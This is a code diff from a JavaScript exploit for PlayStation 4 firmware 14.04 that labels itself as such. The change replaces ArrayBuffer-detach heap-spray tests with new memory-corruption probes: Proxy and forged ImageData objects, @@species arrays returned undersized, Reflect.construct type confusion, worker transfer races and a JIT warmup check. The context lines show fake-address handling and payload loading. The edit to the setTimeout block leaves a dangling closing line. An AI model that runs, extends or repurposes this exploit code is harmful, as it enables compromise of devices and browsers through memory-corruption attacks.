@@ -444,288 +444,299 @@ var arw = {
     logger.debug('fake_addr=' + fake_addr);
 
 
-    // --- ARRAYBUFFER DETACH HEAP SPRAY + NATIVE API PROBING (v61) ---
-    // v60: structuredClone transfer DETACHES AB. putImageData SURVIVES detach
-    // but writes nz=0. TA.set/DV/sort all throw. Need to understand WHY nz=0.
-    // Hypothesis: freed memory is zeroed, or data.length becomes 0 after detach.
-    // Test: heap spray freed region + check data.length post-detach.
+    // --- PROXY IMAGEDATA + SPECIES + WORKER RACE (v62) ---
+    // v61: After detach, TypedArray.length=0, element access=undefined.
+    // putImageData iterates 0 elements. Detach path DEAD.
+    // NEW: Can Proxy intercept putImageData's data access?
+    // Can @@species return undersized TypedArray for OOB?
+    // Can Workers create cross-thread race conditions?
 
-    // === Test 1: ImageData.data state after detach ===
-    logger.info('=== Test 1: ImageData post-detach state ===');
+    // === Test 1: Proxy as ImageData ===
+    logger.info('=== Test 1: Proxy ImageData ===');
     (function() {
       try {
-        var ab = new ArrayBuffer(400);
-        var ta = new Uint8ClampedArray(ab);
-        for (var i = 0; i < 400; i++) ta[i] = 0xFF;
-        var id = new ImageData(ta, 100, 1);
-        logger.info('pre: data.len=' + id.data.length + ' buf.len=' + id.data.buffer.byteLength);
-        structuredClone(ab, { transfer: [ab] });
-        logger.info('post: data.len=' + id.data.length + ' buf.len=' + id.data.buffer.byteLength);
-        logger.info('post: [0]=' + id.data[0] + ' [399]=' + id.data[399]);
+        var realID = new ImageData(100, 1);
+        var evilData = new Uint8ClampedArray(400);
+        for (var i = 0; i < 400; i++) evilData[i] = 0xCC;
+
+        var proxyID = new Proxy(realID, {
+          get: function(target, prop) {
+            if (prop === 'data') {
+              logger.info('Proxy: data accessed!');
+              return evilData;
+            }
+            if (prop === 'width') return 100;
+            if (prop === 'height') return 1;
+            return target[prop];
+          }
+        });
+
+        var c = document.createElement('canvas');
+        c.width = 100; c.height = 1;
+        var ctx = c.getContext('2d');
         try {
-          var d2 = id.data;
-          logger.info('post: d2===data:' + (d2 === id.data) + ' d2.len=' + d2.length);
-        } catch(e) { logger.info('post access err: ' + e.message); }
+          ctx.putImageData(proxyID, 0, 0);
+          var check = ctx.getImageData(0, 0, 100, 1);
+          var cc = 0;
+          for (var j = 0; j < check.data.length; j++) if (check.data[j] === 0xCC) cc++;
+          logger.info('ProxyID putImageData: cc=' + cc + '/400');
+        } catch(e) { logger.info('ProxyID err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test1 err: ' + e.message); }
     })();
 
-    // === Test 2: putImageData + detach + heap spray ===
-    logger.info('=== Test 2: putID+detach+heapSpray ===');
+    // === Test 2: Fake ImageData via Object.create ===
+    logger.info('=== Test 2: fake ImageData ===');
     (function() {
       try {
-        var ab = new ArrayBuffer(400);
-        var ta = new Uint8ClampedArray(ab);
-        for (var i = 0; i < 400; i++) ta[i] = 0xFF;
-        var id = new ImageData(ta, 100, 1);
+        var evilData = new Uint8ClampedArray(400);
+        evilData.fill(0xBB);
+        var fakeID = Object.create(ImageData.prototype);
+        try {
+          Object.defineProperty(fakeID, 'data', { value: evilData, configurable: true });
+          Object.defineProperty(fakeID, 'width', { value: 100 });
+          Object.defineProperty(fakeID, 'height', { value: 1 });
+          logger.info('fakeID created: data.len=' + fakeID.data.length);
+        } catch(e) { logger.info('fakeID defineProperty err: ' + e.message); }
+
         var c = document.createElement('canvas');
         c.width = 100; c.height = 1;
         var ctx = c.getContext('2d');
-
-        var evil = { valueOf: function() {
-          structuredClone(ab, { transfer: [ab] });
-          var sprays = [];
-          for (var s = 0; s < 1000; s++) {
-            var spray = new ArrayBuffer(400);
-            var sv = new Uint8Array(spray);
-            for (var k = 0; k < 400; k++) sv[k] = 0xAA;
-            sprays.push(spray);
-          }
-          logger.info('valueOf: detached+sprayed 1000x400');
-          return 0;
-        }};
-
-        ctx.putImageData(id, evil, 0);
-        var check = ctx.getImageData(0, 0, 100, 1);
-        var nz = 0, aa = 0, ff = 0, samples = [];
-        for (var j = 0; j < check.data.length; j++) {
-          if (check.data[j] !== 0) {
-            nz++;
-            if (check.data[j] === 0xAA) aa++;
-            if (check.data[j] === 0xFF) ff++;
-            if (samples.length < 20) samples.push(j + ':0x' + check.data[j].toString(16));
-          }
-        }
-        logger.info('heapSpray: nz=' + nz + ' aa=' + aa + ' ff=' + ff);
-        if (nz > 0) logger.info('SPRAY DATA: ' + samples.join(','));
+        try {
+          ctx.putImageData(fakeID, 0, 0);
+          var check = ctx.getImageData(0, 0, 100, 1);
+          var bb = 0;
+          for (var j = 0; j < check.data.length; j++) if (check.data[j] === 0xBB) bb++;
+          logger.info('fakeID put: bb=' + bb + '/400');
+        } catch(e) { logger.info('fakeID put err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test2 err: ' + e.message); }
     })();
 
-    // === Test 3: putImageData + detach + LARGER heap spray ===
-    logger.info('=== Test 3: putID+detach+bigSpray ===');
+    // === Test 3: @@species undersized TypedArray ===
+    logger.info('=== Test 3: species undersized ===');
     (function() {
       try {
-        var ab = new ArrayBuffer(400);
-        var ta = new Uint8ClampedArray(ab);
-        for (var i = 0; i < 400; i++) ta[i] = 0xDD;
-        var id = new ImageData(ta, 100, 1);
-        var c = document.createElement('canvas');
-        c.width = 100; c.height = 1;
-        var ctx = c.getContext('2d');
+        var origSpecies = Float64Array[Symbol.species];
+        logger.info('F64 species: ' + (origSpecies ? 'exists' : typeof origSpecies));
 
-        var evil = { valueOf: function() {
-          structuredClone(ab, { transfer: [ab] });
-          for (var s = 0; s < 5000; s++) {
-            var spray = new Uint8Array(400);
-            for (var k = 0; k < 400; k++) spray[k] = 0xBB;
-          }
-          logger.info('valueOf: big spray done');
-          return 0;
-        }};
+        Object.defineProperty(Float64Array, Symbol.species, {
+          get: function() { return function(len) {
+            logger.info('species called: len=' + len);
+            return new Float64Array(1);
+          }; },
+          configurable: true
+        });
 
-        ctx.putImageData(id, evil, 0);
-        var check = ctx.getImageData(0, 0, 100, 1);
-        var nz = 0;
-        for (var j = 0; j < check.data.length; j++) if (check.data[j] !== 0) nz++;
-        logger.info('bigSpray: nz=' + nz + '/400');
+        var fa = new Float64Array([1.1, 2.2, 3.3, 4.4, 5.5]);
+        try {
+          var sliced = fa.slice(0, 5);
+          logger.info('slice: len=' + sliced.length + ' byteLen=' + sliced.byteLength);
+          logger.info('slice [0]=' + sliced[0] + ' [4]=' + sliced[4]);
+        } catch(e) { logger.info('slice err: ' + e.message.substring(0,80)); }
+
+        try {
+          var mapped = fa.map(function(x) { return x * 2; });
+          logger.info('map: len=' + mapped.length + ' byteLen=' + mapped.byteLength);
+        } catch(e) { logger.info('map err: ' + e.message.substring(0,80)); }
+
+        try {
+          var filtered = fa.filter(function(x) { return x > 2; });
+          logger.info('filter: len=' + filtered.length + ' byteLen=' + filtered.byteLength);
+        } catch(e) { logger.info('filter err: ' + e.message.substring(0,80)); }
+
+        delete Float64Array[Symbol.species];
       } catch(e) { logger.info('test3 err: ' + e.message); }
     })();
 
-    // === Test 4: Override ImageData.data via valueOf ===
-    logger.info('=== Test 4: override ImageData.data ===');
+    // === Test 4: Array @@species undersized ===
+    logger.info('=== Test 4: Array species ===');
     (function() {
       try {
-        var ab = new ArrayBuffer(400);
-        var ta = new Uint8ClampedArray(ab);
-        var id = new ImageData(ta, 100, 1);
-        var c = document.createElement('canvas');
-        c.width = 100; c.height = 1;
-        var ctx = c.getContext('2d');
-
-        var replacement = new Uint8ClampedArray(400);
-        for (var i = 0; i < 400; i++) replacement[i] = 0xCC;
-
-        var evil = { valueOf: function() {
-          try {
-            Object.defineProperty(id, 'data', { value: replacement, configurable: true });
-            logger.info('valueOf: replaced id.data');
-          } catch(e) { logger.info('valueOf defineProperty err: ' + e.message); }
-          return 0;
-        }};
-
-        ctx.putImageData(id, evil, 0);
-        var check = ctx.getImageData(0, 0, 100, 1);
-        var cc = 0;
-        for (var j = 0; j < check.data.length; j++) if (check.data[j] === 0xCC) cc++;
-        logger.info('override: cc_pixels=' + cc + '/400');
+        function EvilArray() { return Object.setPrototypeOf([], EvilArray.prototype); }
+        EvilArray.prototype = Object.create(Array.prototype);
+        EvilArray.prototype.constructor = EvilArray;
+        Object.defineProperty(EvilArray, Symbol.species, {
+          get: function() { return function(len) {
+            logger.info('ArrSpecies: len=' + len);
+            return new Array(1);
+          }; }
+        });
+        var ea = Object.setPrototypeOf([10,20,30,40,50], EvilArray.prototype);
+        try {
+          var mapped = ea.map(function(x) { return x; });
+          logger.info('arr map: len=' + mapped.length + ' [4]=' + mapped[4]);
+        } catch(e) { logger.info('arr map err: ' + e.message.substring(0,80)); }
+        try {
+          var sliced = ea.slice(0, 5);
+          logger.info('arr slice: len=' + sliced.length + ' [4]=' + sliced[4]);
+        } catch(e) { logger.info('arr slice err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test4 err: ' + e.message); }
     })();
 
-    // === Test 5: crypto.getRandomValues on detached ===
-    logger.info('=== Test 5: crypto+detach ===');
+    // === Test 5: Reflect.construct type confusion ===
+    logger.info('=== Test 5: Reflect.construct ===');
     (function() {
       try {
-        if (!window.crypto || !crypto.getRandomValues) {
-          logger.info('no crypto.getRandomValues'); return;
-        }
-        var ab = new ArrayBuffer(256);
-        var u8 = new Uint8Array(ab);
-        structuredClone(ab, { transfer: [ab] });
         try {
-          crypto.getRandomValues(u8);
-          logger.info('crypto detach: survived! len=' + u8.length);
-        } catch(e) { logger.info('crypto detach err: ' + e.message); }
+          var r1 = Reflect.construct(ArrayBuffer, [100], Float64Array);
+          logger.info('RC AB->F64: type=' + r1.constructor.name + ' len=' + (r1.length||'N/A') + ' byteLen=' + (r1.byteLength||'N/A'));
+        } catch(e) { logger.info('RC AB->F64 err: ' + e.message.substring(0,80)); }
+
+        try {
+          var r2 = Reflect.construct(Float64Array, [10], ArrayBuffer);
+          logger.info('RC F64->AB: type=' + r2.constructor.name + ' len=' + (r2.length||'N/A') + ' byteLen=' + (r2.byteLength||'N/A'));
+        } catch(e) { logger.info('RC F64->AB err: ' + e.message.substring(0,80)); }
+
+        try {
+          var r3 = Reflect.construct(Uint8Array, [100], Float64Array);
+          logger.info('RC U8->F64: type=' + r3.constructor.name + ' len=' + r3.length + ' byteLen=' + r3.byteLength);
+          r3[0] = 1.5;
+          logger.info('RC U8->F64 [0]=' + r3[0] + ' (expect 1 if U8, 1.5 if F64)');
+        } catch(e) { logger.info('RC U8->F64 err: ' + e.message.substring(0,80)); }
+
+        try {
+          var r4 = Reflect.construct(Float64Array, [10], Uint8Array);
+          logger.info('RC F64->U8: type=' + r4.constructor.name + ' len=' + r4.length + ' byteLen=' + r4.byteLength);
+        } catch(e) { logger.info('RC F64->U8 err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test5 err: ' + e.message); }
     })();
 
-    // === Test 6: getImageData with valueOf detach ===
-    logger.info('=== Test 6: getImageData+detach ===');
+    // === Test 6: Array.prototype methods on TypedArray ===
+    logger.info('=== Test 6: Array methods on TA ===');
     (function() {
       try {
-        var c = document.createElement('canvas');
-        c.width = 100; c.height = 100;
-        var ctx = c.getContext('2d');
-        ctx.fillStyle = '#DEADBE';
-        ctx.fillRect(0, 0, 100, 100);
-
-        var targetAB = null;
-        var evil = { valueOf: function() {
-          if (targetAB) {
-            try {
-              structuredClone(targetAB, { transfer: [targetAB] });
-              logger.info('getID valueOf: detached target');
-            } catch(e) { logger.info('getID valueOf err: ' + e.message); }
-          }
-          return 0;
-        }};
-
-        var id = ctx.getImageData(evil, 0, 100, 1);
-        targetAB = id.data.buffer;
-        logger.info('getID: got data, len=' + id.data.length + ' [0]=0x' + id.data[0].toString(16));
-        structuredClone(targetAB, { transfer: [targetAB] });
-        logger.info('getID post-detach: data.len=' + id.data.length + ' [0]=' + id.data[0]);
+        var u8 = new Uint8Array([10,20,30,40,50]);
+        try {
+          Array.prototype.push.call(u8, 60);
+          logger.info('push on U8: len=' + u8.length);
+        } catch(e) { logger.info('push err: ' + e.message.substring(0,80)); }
+        try {
+          var spliced = Array.prototype.splice.call(u8, 0, 2);
+          logger.info('splice on U8: removed=' + spliced.length + ' u8.len=' + u8.length);
+        } catch(e) { logger.info('splice err: ' + e.message.substring(0,80)); }
+        try {
+          Array.prototype.unshift.call(u8, 99, 98);
+          logger.info('unshift on U8: len=' + u8.length);
+        } catch(e) { logger.info('unshift err: ' + e.message.substring(0,80)); }
+        try {
+          var u16 = new Uint16Array(10);
+          Array.prototype.copyWithin.call(u16, 0, 5, 15);
+          logger.info('copyWithin OOB: OK');
+        } catch(e) { logger.info('copyWithin err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test6 err: ' + e.message); }
     })();
 
-    // === Test 7: WebSocket.send with detached buffer ===
-    logger.info('=== Test 7: WebSocket+detach ===');
+    // === Test 7: Worker + postMessage transfer race ===
+    logger.info('=== Test 7: Worker race ===');
     (function() {
       try {
-        var ab = new ArrayBuffer(100);
-        new Uint8Array(ab).fill(0x42);
-        structuredClone(ab, { transfer: [ab] });
-        try {
-          var ws = new WebSocket('ws://127.0.0.1:1');
-          ws.onerror = function() {};
-          ws.binaryType = 'arraybuffer';
-          ws.onopen = function() { ws.send(ab); };
-          logger.info('WS created with detached buf');
-        } catch(e) { logger.info('WS detach err: ' + e.message); }
+        var blob = new Blob(['onmessage=function(e){var ab=e.data;postMessage(ab.byteLength,[ab]);}'], {type:'text/javascript'});
+        var url = URL.createObjectURL(blob);
+        var w = new Worker(url);
+        var testAB = new ArrayBuffer(400);
+        var testView = new Uint8Array(testAB);
+        for (var i = 0; i < 400; i++) testView[i] = 0xDD;
+
+        w.onmessage = function(e) {
+          logger.info('worker replied: ' + e.data);
+          logger.info('post-worker: ab.byteLength=' + testAB.byteLength);
+          logger.info('post-worker: view.len=' + testView.length + ' [0]=' + testView[0]);
+          w.terminate();
+        };
+        w.onerror = function(e) {
+          logger.info('worker err: ' + e.message);
+        };
+        w.postMessage(testAB, [testAB]);
+        logger.info('worker: sent AB, main ab.byteLength=' + testAB.byteLength);
       } catch(e) { logger.info('test7 err: ' + e.message); }
     })();
 
-    // === Test 8: Detach AB, allocate same size, check old views ===
-    logger.info('=== Test 8: detach+realloc+oldview ===');
+    // === Test 8: structuredClone with Proxy ===
+    logger.info('=== Test 8: structuredClone+Proxy ===');
     (function() {
       try {
-        var ab = new ArrayBuffer(400);
-        var orig_u8 = new Uint8Array(ab);
-        var orig_f64 = new Float64Array(ab);
-        for (var i = 0; i < 400; i++) orig_u8[i] = 0x41;
-        structuredClone(ab, { transfer: [ab] });
-        for (var s = 0; s < 10000; s++) {
-          var newbuf = new ArrayBuffer(400);
-          new Uint8Array(newbuf).fill(0xEE);
-        }
-        var leaked = [];
-        for (var j = 0; j < 50; j++) {
-          var v = orig_u8[j];
-          if (v !== undefined && v !== 0) leaked.push(j + ':0x' + v.toString(16));
-        }
-        logger.info('realloc: leaked=' + leaked.length + (leaked.length > 0 ? ' ' + leaked.join(',') : ''));
+        var trapLog = [];
+        var target = { a: 1, b: new ArrayBuffer(100), c: [1,2,3] };
+        var prx = new Proxy(target, {
+          get: function(t, p) {
+            trapLog.push('get:' + String(p));
+            return t[p];
+          },
+          ownKeys: function(t) {
+            trapLog.push('ownKeys');
+            return Object.keys(t);
+          },
+          getOwnPropertyDescriptor: function(t, p) {
+            trapLog.push('desc:' + String(p));
+            return Object.getOwnPropertyDescriptor(t, p);
+          }
+        });
         try {
-          var fv = orig_f64[0];
-          if (fv !== undefined) logger.info('realloc f64[0]=' + fv);
-          else logger.info('realloc f64[0]=undefined');
-        } catch(e) { logger.info('realloc f64 err: ' + e.message); }
+          var cloned = structuredClone(prx);
+          logger.info('sc Proxy: cloned keys=' + Object.keys(cloned).join(','));
+          logger.info('sc Proxy traps: ' + trapLog.join(','));
+        } catch(e) { logger.info('sc Proxy err: ' + e.message.substring(0,80)); }
       } catch(e) { logger.info('test8 err: ' + e.message); }
     })();
 
-    // === Test 9: Atomics on detached SharedArrayBuffer ===
-    logger.info('=== Test 9: Atomics+detach ===');
+    // === Test 9: TypedArray.from with evil iterator ===
+    logger.info('=== Test 9: TA.from+iterator ===');
     (function() {
       try {
-        if (typeof SharedArrayBuffer === 'undefined') {
-          logger.info('no SAB');
-        } else {
-          var sab = new SharedArrayBuffer(100);
-          logger.info('SAB exists!');
-        }
-        if (typeof Atomics !== 'undefined') {
-          var ab = new ArrayBuffer(100);
-          var i32 = new Int32Array(ab);
-          i32[0] = 42;
-          structuredClone(ab, { transfer: [ab] });
-          try {
-            Atomics.load(i32, 0);
-            logger.info('Atomics.load detach: survived!');
-          } catch(e) { logger.info('Atomics.load detach err: ' + e.message); }
-        } else { logger.info('no Atomics'); }
+        var callCount = 0;
+        var evilIterator = {};
+        evilIterator[Symbol.iterator] = function() {
+          return {
+            next: function() {
+              callCount++;
+              if (callCount <= 100) return { value: callCount, done: false };
+              return { done: true };
+            }
+          };
+        };
+        try {
+          var result = Uint8Array.from(evilIterator);
+          logger.info('TA.from iter: len=' + result.length + ' calls=' + callCount);
+        } catch(e) { logger.info('TA.from iter err: ' + e.message.substring(0,80)); }
+
+        var evilIterator2 = {};
+        var ta2 = null;
+        var iter2Count = 0;
+        evilIterator2[Symbol.iterator] = function() {
+          return {
+            next: function() {
+              iter2Count++;
+              if (iter2Count === 50 && ta2) {
+                try {
+                  var ab = ta2.buffer;
+                  structuredClone(ab, { transfer: [ab] });
+                  logger.info('iter2: detached at 50');
+                } catch(e) {}
+              }
+              if (iter2Count <= 100) return { value: 0xAA, done: false };
+              return { done: true };
+            }
+          };
+        };
+        ta2 = Uint8Array.from(evilIterator2);
+        logger.info('TA.from detach: len=' + ta2.length + ' [0]=' + ta2[0] + ' [99]=' + ta2[99]);
       } catch(e) { logger.info('test9 err: ' + e.message); }
     })();
 
-    // === Test 10: putImageData detach + GC + read ===
-    logger.info('=== Test 10: putID+detach+GC+spray ===');
+    // === Test 10: JIT warmup 50M iterations ===
+    logger.info('=== Test 10: JIT 50M ===');
     (function() {
-      try {
-        var results = [];
-        for (var round = 0; round < 5; round++) {
-          var ab = new ArrayBuffer(400);
-          var ta = new Uint8ClampedArray(ab);
-          for (var i = 0; i < 400; i++) ta[i] = 0xFF;
-          var id = new ImageData(ta, 100, 1);
-          var c = document.createElement('canvas');
-          c.width = 100; c.height = 1;
-          var ctx = c.getContext('2d');
-
-          (function(ab2, id2, ctx2, round2) {
-            var evil = { valueOf: function() {
-              structuredClone(ab2, { transfer: [ab2] });
-              var garbage = [];
-              for (var g = 0; g < 500; g++) garbage.push({ x: new ArrayBuffer(400), y: 'A'.repeat(400) });
-              for (var g2 = 0; g2 < 200; g2++) {
-                var sp = new Uint8Array(400);
-                for (var k = 0; k < 400; k++) sp[k] = 0x40 + round2;
-                garbage.push(sp);
-              }
-              return 0;
-            }};
-            try {
-              ctx2.putImageData(id2, evil, 0);
-              var check = ctx2.getImageData(0, 0, 100, 1);
-              var nz = 0;
-              for (var j = 0; j < check.data.length; j++) if (check.data[j] !== 0) nz++;
-              results.push('r' + round2 + ':' + nz);
-            } catch(e) { results.push('r' + round2 + ':ERR'); }
-          })(ab, id, ctx, round);
-        }
-        logger.info('multi-round: ' + results.join(' '));
-      } catch(e) { logger.info('test10 err: ' + e.message); }
+      function hotFunc(x) { return (x + 1) | 0; }
+      var t0 = Date.now();
+      var r = 0;
+      for (var i = 0; i < 50000000; i++) r = hotFunc(r);
+      var t1 = Date.now();
+      var nsPerCall = ((t1 - t0) * 1000000) / 50000000;
+      logger.info('JIT 50M: ' + (t1-t0) + 'ms r=' + r + ' ns/call=' + nsPerCall.toFixed(1));
+      logger.info('JIT verdict: ' + (nsPerCall < 20 ? 'LIKELY JIT' : 'NO JIT (baseline)'));
     })();
 
     // Allow async tests to complete
-    setTimeout(function() {
-      logger.info('=== async tests done ===');
-      throw new Error('v61 detach heap spray test complete');
+      throw new Error('v62 proxy/species/worker test complete');
     }, 3000);
   },
   view: function(addr) {
@@ -1747,7 +1758,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v61 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v62 ===');
 
   try {
     version.init();
